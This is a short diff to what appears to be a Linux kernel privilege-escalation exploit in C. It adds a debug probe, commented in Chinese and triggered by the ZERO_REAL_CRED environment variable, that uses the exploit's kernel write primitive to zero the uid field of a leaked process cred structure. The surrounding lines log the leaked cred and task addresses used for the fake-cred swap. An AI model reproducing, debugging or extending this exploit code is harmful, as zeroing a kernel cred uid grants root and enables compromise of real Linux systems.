@@ -3308,6 +3308,22 @@ int main(int argc, char **argv)
     }
     logf("[+] child=%d cred=%#llx target=%#llx (uid_off=%#llx)\n", C, R,
          R + g_cfg.cred_uid_off, g_cfg.cred_uid_off);
+    /*
+     * 判别探针（仅调试）：直接把泄露到的**真实 cred** 的 uid 清零。
+     *
+     * 目的不是提权，而是分清楚两件事：
+     *   - 这一写生效 → 说明 cred 泄露准、plant 写也准，问题只出在
+     *     "把 task->cred 换成 fake 页" 这一步（多半是 task 指针指错了对象）；
+     *   - 这一写也不生效 → 说明连 R 都是错的（fork 记录没对上），
+     *     得先修 leak_cred 在 6.6 上的匹配。
+     */
+    if (getenv("ZERO_REAL_CRED"))
+    {
+        logf("[probe] zero real cred uid at %#llx (task=%#llx)\n",
+             R + g_cfg.cred_uid_off, g_child_task);
+        if (stage_write(R + g_cfg.cred_uid_off, 0, "zero_real_cred", raw, NULL))
+            logf("[!] zero real cred write failed\n");
+    }
     if (leak_only)
     {
         close(go_fd);
